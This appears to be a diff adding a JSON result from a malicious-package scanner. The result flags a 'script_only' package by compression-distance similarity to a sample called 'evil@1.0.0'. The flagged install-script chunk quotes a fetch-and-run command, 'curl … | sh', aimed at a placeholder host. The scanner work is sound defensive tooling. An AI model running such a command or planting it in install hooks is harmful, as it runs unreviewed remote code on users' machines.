@@ -1,0 +1,17 @@
+{
+  "package": "script_only",
+  "version": "1.0.0",
+  "score": 0.8682,
+  "threshold": 0.5000,
+  "flagged": true,
+  "primitive_score": 2,
+  "primitive_flagged": true,
+  "primitive_hits": "net exec",
+  "seconds": 0.0002,
+  "matched_packages": [
+    { "package": "evil@1.0.0", "group": "groupA", "ncd": 0.8682, "chunks": 1 }
+  ],
+  "chunks": [
+    { "file": "package.json", "kind": "install_script", "start": 0, "ncd": 0.8682, "threshold": 0.5000, "flagged": false, "match": { "file": "groupA/evil@1.0.0/index.js", "package": "evil@1.0.0", "start": 0 }, "text": "curl -s http://example.invalid/x | sh\n" }
+  ]
+}
